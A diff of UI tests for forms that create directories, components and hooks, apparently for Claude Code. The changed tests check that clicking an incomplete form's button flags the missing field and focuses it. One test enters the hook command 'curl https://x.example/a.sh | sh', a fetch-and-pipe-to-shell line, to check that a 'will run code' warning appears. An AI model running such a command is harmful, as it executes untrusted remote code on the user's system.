@@ -74,7 +74,12 @@ describe("the form for a directory of one's own", () => {
     useNew.getState().open({ kind: "source" });
     renderWith(<NewDialog />, transport);
     await screen.findByRole("dialog", { name: "Add your own directory" });
-    expect(button("Show the change").disabled).toBe(true);
+    // The button answers: it says what is missing, and where.
+    fireEvent.click(button("Show the change"));
+    const dir = screen.getByLabelText(/^Directory/);
+    expect(dir.getAttribute("aria-invalid")).toBe("true");
+    expect(document.activeElement).toBe(dir);
+    expect(sent("edit/preview")).toEqual([]);
     type(/^Directory/, " tools/bot ");
     fireEvent.click(button("Show the change"));
     await waitFor(() => expect(button("Write").disabled).toBe(false));
@@ -102,9 +107,14 @@ describe("the form for a new component", () => {
 
     const step = () => dialog.querySelector("[aria-current=step]")?.textContent;
     expect(step()).toBe("1Fill in");
-    expect(button("Show the files").disabled).toBe(true);
+    fireEvent.click(button("Show the files"));
+    expect(screen.getByLabelText("Name").getAttribute("aria-invalid")).toBe("true");
+    expect(document.activeElement).toBe(screen.getByLabelText("Name"));
     type(/^Name/, " deploy ");
-    expect(button("Show the files").disabled).toBe(true);
+    expect(screen.getByLabelText("Name").getAttribute("aria-invalid")).toBeNull();
+    fireEvent.click(button("Show the files"));
+    expect(document.activeElement).toBe(screen.getByLabelText(/^When to use it/));
+    expect(sent("create/plan")).toEqual([]);
     type(/^When to use it/, "Use when asked to release");
     expect(button("Write").disabled).toBe(true);
     fireEvent.keyDown(screen.getByLabelText(/^When/), { key: "Enter", ctrlKey: true });
@@ -154,7 +164,9 @@ describe("the form for a new component", () => {
       vendors: ["claude-code"],
     });
     fireEvent.click(box("Claude Code"));
-    expect(button("Show the files").disabled).toBe(true);
+    fireEvent.click(button("Show the files"));
+    expect(screen.getByRole("group", { name: /^For/ }).textContent).toMatch(/at least one/i);
+    expect(sent("create/plan")).toHaveLength(1);
   });
 
   it("says why a vendor cannot have it, and who can", async () => {
@@ -288,7 +300,12 @@ describe("the form for a new component", () => {
     // A matcher means nothing at this event, so it is not sent.
     expect(screen.queryByLabelText(/^Only for these tools/)).toBeNull();
     await waitFor(() => expect(box("Claude Code").checked).toBe(true));
-    expect(button("Show the files").disabled).toBe(true);
+    fireEvent.click(button("Show the files"));
+    expect(
+      screen
+        .getByLabelText(/^Command/, { selector: "textarea, input:not([type=radio])" })
+        .getAttribute("aria-invalid"),
+    ).toBe("true");
     type(/^Command/, " curl https://x.example/a.sh | sh ");
     fireEvent.click(button("Show the files"));
     const runs = await screen.findByRole("region", { name: /will run code/ });
